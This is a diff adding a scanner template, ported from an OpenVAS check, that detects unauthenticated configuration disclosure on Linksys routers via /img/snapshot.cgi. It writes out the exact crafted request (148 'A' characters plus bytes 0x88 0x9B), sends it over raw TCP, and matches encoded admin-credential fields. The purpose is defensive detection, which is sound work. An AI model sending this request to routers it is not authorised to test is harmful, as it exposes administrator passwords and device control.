@@ -1,0 +1,107 @@
+# Linksys routers — configuration disclosure through /img/snapshot.cgi (Nov 2014)
+#
+# Several Linksys routers (and rebranded models) hand their whole configuration, encoded with a
+# custom base64 alphabet, to an unauthenticated request for /img/snapshot.cgi whose query string is
+# 148 "A" characters followed by the two bytes 0x88 0x9B. The reply is a download with
+# "Content-type: application/configuration"; the decoded text holds admin_name and admin_password.
+#
+# Detection (QoD 75):
+#   1. The raw request (sent verbatim: the query holds the non-UTF-8 bytes 0x88 0x9B) is answered with
+#      the header "Content-type: application/configuration".
+#   2. The body, in the custom base64 alphabet, contains the encoding of admin_password or admin_name
+#      (the encoded words are searched in the three possible 3-byte alignments, so no decoding is needed).
+#   3. Control: the same request to a random absent /img/noctis-<token>.cgi must not give the header,
+#      so servers answering every request alike are discarded.
+# Read-only: the configuration is never stored in the finding.
+#
+# No CVE is assigned; CVSS is left unset.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_multiple_linksys_11_14_info_disclosure.nasl (GPL-2.0-only).
+# Improvement over the NASL: it needs the Linksys CPE detected first; this feed probes the path
+# directly, and adds a control request.
+uid: 111dbd40-94ce-4c6d-aac4-a3753f49f67e
+name: "Linksys router configuration disclosure via /img/snapshot.cgi"
+description: |
+  Several Linksys routers return their complete configuration, including the administrator name and
+  password, to an unauthenticated request for /img/snapshot.cgi whose query string is 148 "A"
+  characters followed by the bytes 0x88 0x9B.
+
+  This check sends that request verbatim and reports the router when the reply is a
+  "Content-type: application/configuration" download whose (custom-base64) body contains the encoded
+  admin_password or admin_name field. The same request sent to an absent path must not return the
+  header, so a server answering every request alike is not reported. The configuration is not stored.
+cves: []
+severity: critical
+category: exposure
+confidence_base: 0.30
+tags: [linksys, router, config-disclosure, snapshot-cgi]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2014/gb_multiple_linksys_11_14_info_disclosure.nasl (GPL-2.0-only)
+  - "https://www.exploit-db.com/exploits/38455"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = crap(148, "A");
+      let tail = hexstr(a) + "889b" + hexstr(" HTTP/1.0\r\n\r\n");
+      let tok = "nc" + rand_hex(5);
+      #{
+        probe: hexstr("GET /img/snapshot.cgi?") + tail,
+        ctl: hexstr("GET /img/" + tok + ".cgi?") + tail
+      }
+    store_as: q
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {connected: false, responses: []}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, responses: []}
+
+  - id: probe
+    action: tcp_dialogue
+    port: "{{port}}"
+    read_banner: false
+    send_hex: "{{q.probe}}"
+    timeout_secs: 10
+    store_as: probe
+
+  - id: control
+    action: tcp_dialogue
+    port: "{{port}}"
+    read_banner: false
+    send_hex: "{{q.ctl}}"
+    timeout_secs: 10
+    condition: "probe.connected == true"
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let pb = if probe.responses.len() > 0 { probe.responses[0] } else { "" };
+      let cb = if ctl.responses.len() > 0 { ctl.responses[0] } else { "" };
+      let h = "(?i)content-type:\\s*application/configuration";
+      let enc = "cTwpV6Coe6B6c6Su|ZM2fcw9tXVBzg49x|XTJnaT1keMKze6gr|XTJnaT1kcyKn|ZM2fcw9pXT2w|cTwpV41o";
+      #{ ok: ereg(h, pb) && ereg(enc, pb) && !ereg(h, cb) && ctl.connected == true }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Linksys router configuration disclosure via /img/snapshot.cgi"
+        description: "The crafted /img/snapshot.cgi request was answered without authentication with a configuration download (Content-type: application/configuration) whose encoded body holds the admin_name/admin_password fields, while the same request to an absent path was not: anyone who can reach the router's web interface can read its configuration and administrator password."
+        remediation: "Install a firmware update that fixes the snapshot.cgi handler, and do not expose the router's web interface to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /img/snapshot.cgi with the crafted query returned an application/configuration download containing the encoded admin credentials fields (content not stored)"
